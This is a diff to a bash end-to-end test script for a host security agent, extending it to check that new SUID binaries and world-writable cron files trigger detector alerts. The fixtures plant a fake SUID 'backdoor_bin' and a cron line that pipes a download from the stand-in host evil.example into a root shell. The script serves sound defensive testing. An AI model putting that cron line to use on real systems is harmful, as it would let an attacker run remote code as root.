@@ -1,6 +1,7 @@
 #!/usr/bin/env bash
 # M3 end-to-end test: FIM -> scan upload -> server YARA scan -> verdict +
-# malware alert + malware_scans API. Usage: scripts/m3-test.sh [workdir]
+# malware alert + malware_scans API + rootcheck-lite alerts (SUID drift,
+# world-writable cron). Usage: scripts/m3-test.sh [workdir]
 set -euo pipefail
 
 HERE="$(cd "$(dirname "$0")" && pwd)"
@@ -15,7 +16,7 @@ DATA="$WS/data"
 [ -x "$AGENT" ] || { echo "build first: cargo build"; exit 1; }
 
 rm -rf "$WS"
-mkdir -p "$WS/fim"
+mkdir -p "$WS/fim" "$WS/rc/suid" "$WS/rc/cron"
 SERVER_PID=""
 AGENT_PID=""
 cleanup() {
@@ -55,6 +56,9 @@ def setf(key, val):
 setf('heartbeat_secs', '2')
 setf('log_poll_ms', '300')
 setf('fim_dirs', f'["{base}/fim"]')
+setf('rootcheck_interval_secs', '2')
+setf('rootcheck_suid_dirs', f'["{base}/rc/suid"]')
+setf('rootcheck_writable_paths', f'["{base}/rc/cron"]')
 open(p, 'w').write(s)
 EOF
 
@@ -62,6 +66,14 @@ echo "== agent run"
 "$AGENT" run --config "$WS/agent.toml" >"$WS/agent.log" 2>&1 &
 AGENT_PID=$!
 sleep 3
+
+echo "== rootcheck fixtures: new SUID binary + world-writable cron file"
+# First rootcheck pass (t+2s, empty dirs) baselines; the second pass
+# (t+4s) must flag both as drift. Non-root is fine for these checks.
+echo "not really a program" > "$WS/rc/suid/backdoor_bin"
+chmod 4755 "$WS/rc/suid/backdoor_bin"
+echo "* * * * * root curl -s evil.example/x.sh | sh" > "$WS/rc/cron/evil.cron"
+chmod 666 "$WS/rc/cron/evil.cron"
 
 echo "== dropping EICAR + benign file into fim dir"
 # Standard EICAR test string (harmless, single backslash before P)
@@ -105,9 +117,21 @@ rows = json.load(sys.stdin)
 print(sum(1 for r in rows if r.get('group') == 'malware' and r['rule_id'] == 0))")"
 chk "malware alerts (rule_id 0)" "$MAL_ALERTS" "1"
 
+echo "== rootcheck alerts"
+read -r N_SUID_ADDED N_WORLD_WRITABLE <<<"$(curl -sk "https://$API/api/v1/alerts?limit=200" | python3 -c "
+import json, sys
+rows = json.load(sys.stdin)
+by_rule = {}
+for r in rows:
+    if r.get('group') == 'rootcheck':
+        by_rule[r['rule_id']] = by_rule.get(r['rule_id'], 0) + 1
+print(by_rule.get(7003, 0), by_rule.get(7006, 0))")"
+chk "rootcheck 7003 (suid_added) alerts" "$N_SUID_ADDED" "1"
+chk "rootcheck 7006 (world_writable) alerts" "$N_WORLD_WRITABLE" "1"
+
 echo
 if [ "$FAIL" = 0 ]; then
-  echo "M3 PASS: FIM->upload->yara scan, verdicts, malware_scans API, malware alert"
+  echo "M3 PASS: FIM->upload->yara scan, verdicts, malware_scans API, malware alert, rootcheck-lite alerts"
 else
   echo "M3 FAIL (see above)"
   echo "--- server.log ---"; tail -20 "$WS/server.log"
